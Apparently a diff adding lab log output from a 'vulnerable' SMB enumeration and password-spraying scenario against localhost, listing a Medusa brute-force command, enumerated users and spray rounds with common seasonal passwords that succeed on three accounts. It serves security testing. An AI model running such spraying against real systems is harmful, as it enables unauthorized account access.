@@ -1,0 +1,36 @@
+========================================================================
+Scenario : SMB Enumeration & Password Spraying (VULNERABLE)
+Attempts : 20 | Findings: 3 | Blocked: 0 | Time: 0.015s
+Enumerated Users: admin, msfadmin, backup, caroline, support
+------------------------------------------------------------------------
+# Medusa equivalent: medusa -h 127.0.0.1 -n 64655 -U wordlists/users.txt -p <PASS> -M smbnt
+[ENUM] Valid user confirmed: admin
+[ENUM] Valid user confirmed: msfadmin
+[ENUM] Valid user confirmed: backup
+[ENUM] Valid user confirmed: caroline
+[ENUM] Valid user confirmed: support
+[SPRAY-ROUND] Testing single password across 5 users: Welcome2026!
+[TRY] User: admin | Pass: Welcome2026! -> AUTH_FAIL
+[TRY] User: msfadmin | Pass: Welcome2026! -> AUTH_FAIL
+[TRY] User: backup | Pass: Welcome2026! -> AUTH_FAIL
+[SUCCESS] ACCOUNT FOUND: [smb] User: caroline Password: Welcome2026!
+[SUCCESS] ACCOUNT FOUND: [smb] User: support Password: Welcome2026!
+[SPRAY-ROUND] Testing single password across 5 users: Winter2026!
+[TRY] User: admin | Pass: Winter2026! -> AUTH_FAIL
+[TRY] User: msfadmin | Pass: Winter2026! -> AUTH_FAIL
+[SUCCESS] ACCOUNT FOUND: [smb] User: backup Password: Winter2026!
+[TRY] User: caroline | Pass: Winter2026! -> AUTH_FAIL
+[TRY] User: support | Pass: Winter2026! -> AUTH_FAIL
+[SPRAY-ROUND] Testing single password across 5 users: Empresa@123
+[TRY] User: admin | Pass: Empresa@123 -> AUTH_FAIL
+[TRY] User: msfadmin | Pass: Empresa@123 -> AUTH_FAIL
+[TRY] User: backup | Pass: Empresa@123 -> AUTH_FAIL
+[TRY] User: caroline | Pass: Empresa@123 -> AUTH_FAIL
+[TRY] User: support | Pass: Empresa@123 -> AUTH_FAIL
+[SPRAY-ROUND] Testing single password across 5 users: Mudar@123
+[TRY] User: admin | Pass: Mudar@123 -> AUTH_FAIL
+[TRY] User: msfadmin | Pass: Mudar@123 -> AUTH_FAIL
+[TRY] User: backup | Pass: Mudar@123 -> AUTH_FAIL
+[TRY] User: caroline | Pass: Mudar@123 -> AUTH_FAIL
+[TRY] User: support | Pass: Mudar@123 -> AUTH_FAIL
+========================================================================
